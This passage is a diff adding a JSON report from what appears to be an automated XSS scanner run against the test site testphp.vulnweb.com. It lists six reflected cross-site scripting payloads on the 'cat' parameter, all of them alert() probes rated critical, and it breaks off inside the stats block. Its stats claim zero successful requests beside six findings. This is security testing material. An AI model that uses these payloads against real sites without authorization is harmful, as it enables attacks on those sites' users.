@@ -1,0 +1,111 @@
+{
+  "timestamp": "20260227_115805",
+  "target": "http://testphp.vulnweb.com/listproducts.php?cat=1",
+  "results": [
+    {
+      "id": "1f1bcc19",
+      "timestamp": "2026-02-27T11:57:48.811366",
+      "vuln_type": "XSS",
+      "severity": "Critical",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=%3Csvg+onload%3Dalert%281%29%3E",
+      "param": "cat",
+      "payload": "<svg onload=alert(1)>",
+      "evidence": [
+        "Payload reflected in response",
+        "Script indicators found"
+      ],
+      "screenshot": "screenshots/PoC_1.png",
+      "response_code": 200,
+      "poc_number": 1
+    },
+    {
+      "id": "4fc40d10",
+      "timestamp": "2026-02-27T11:57:51.441927",
+      "vuln_type": "XSS",
+      "severity": "Critical",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E",
+      "param": "cat",
+      "payload": "<img src=x onerror=alert(1)>",
+      "evidence": [
+        "Payload reflected in response",
+        "Script indicators found"
+      ],
+      "screenshot": "screenshots/PoC_2.png",
+      "response_code": 200,
+      "poc_number": 2
+    },
+    {
+      "id": "d9a6fbfd",
+      "timestamp": "2026-02-27T11:57:53.796608",
+      "vuln_type": "XSS",
+      "severity": "Critical",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E",
+      "param": "cat",
+      "payload": "<script>alert(\"XSS\")</script>",
+      "evidence": [
+        "Payload reflected in response",
+        "Script indicators found"
+      ],
+      "screenshot": "screenshots/PoC_3.png",
+      "response_code": 200,
+      "poc_number": 3
+    },
+    {
+      "id": "d7d5d603",
+      "timestamp": "2026-02-27T11:57:56.249097",
+      "vuln_type": "XSS",
+      "severity": "Critical",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=%3Cbody+onload%3Dalert%281%29%3E",
+      "param": "cat",
+      "payload": "<body onload=alert(1)>",
+      "evidence": [
+        "Payload reflected in response",
+        "Script indicators found"
+      ],
+      "screenshot": "screenshots/PoC_4.png",
+      "response_code": 200,
+      "poc_number": 4
+    },
+    {
+      "id": "7891a984",
+      "timestamp": "2026-02-27T11:57:58.763269",
+      "vuln_type": "XSS",
+      "severity": "Critical",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=%27%22--%3E%3C%2Fstyle%3E%3C%2FscRipt%3E%3CscRipt%3Ealert%281%29%3C%2FscRipt%3E",
+      "param": "cat",
+      "payload": "'\"--></style></scRipt><scRipt>alert(1)</scRipt>",
+      "evidence": [
+        "Payload reflected in response",
+        "Script indicators found"
+      ],
+      "screenshot": "screenshots/PoC_5.png",
+      "response_code": 200,
+      "poc_number": 5
+    },
+    {
+      "id": "41f94fa3",
+      "timestamp": "2026-02-27T11:58:01.771672",
+      "vuln_type": "XSS",
+      "severity": "Critical",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=%3Ciframe+src%3D%22javascript%3Aalert%28%60xss%60%29%22%3E",
+      "param": "cat",
+      "payload": "<iframe src=\"javascript:alert(`xss`)\">",
+      "evidence": [
+        "Payload reflected in response",
+        "Script indicators found"
+      ],
+      "screenshot": "screenshots/PoC_6.png",
+      "response_code": 200,
+      "poc_number": 6
+    }
+  ],
+  "stats": {
+    "requests_sent": 9,
+    "requests_success": 0,
+    "errors": 0,
+    "warnings": 0,
+    "critical_findings": 6,
+    "high_findings": 0,
+    "medium_findings": 0,
+    "low_findings": 0,
+    "start_time": 
